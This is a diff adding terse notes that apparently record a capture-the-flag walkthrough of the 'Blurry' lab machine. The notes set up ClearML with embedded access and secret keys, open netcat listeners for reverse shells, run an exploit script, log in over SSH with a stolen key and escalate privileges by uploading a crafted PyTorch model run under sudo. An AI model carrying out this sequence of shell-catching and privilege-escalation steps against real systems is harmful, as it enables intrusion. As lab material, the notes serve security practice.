@@ -1,0 +1,26 @@
+blurry.htb app.blurry.htb chat.blurry.htb api.blurry.htb
+app.blurry.htb: login with random user
+
+setup:
+$ pip install clearml
+$ suod clearml-init
+
+api {
+  web_server: http://app.blurry.htb
+  api_server: http://api.blurry.htb
+  files_server: http://files.blurry.htb
+  credentials {
+    "access_key" = "N28DE7BF3QO2IQ1ZNIV8"
+    "secret_key" = "Quy2Q6hZudTLlprQHmTDkyr1zzJUeQl6PEYZ2LGIHe3BfbuCZe"
+  }
+}
+
+$ nc -lvnp 4554
+$ sudo python3 exploit.py
+$ ssh -i id_rsa jippity@blurry.htb
+
+$ sudo pip install torch
+$ python3 createmodel.py
+--> upload model to /models
+$ nc -lvnp 4444
+jippity$ sudo /usr/bin/evaluate_model /models/*.pth
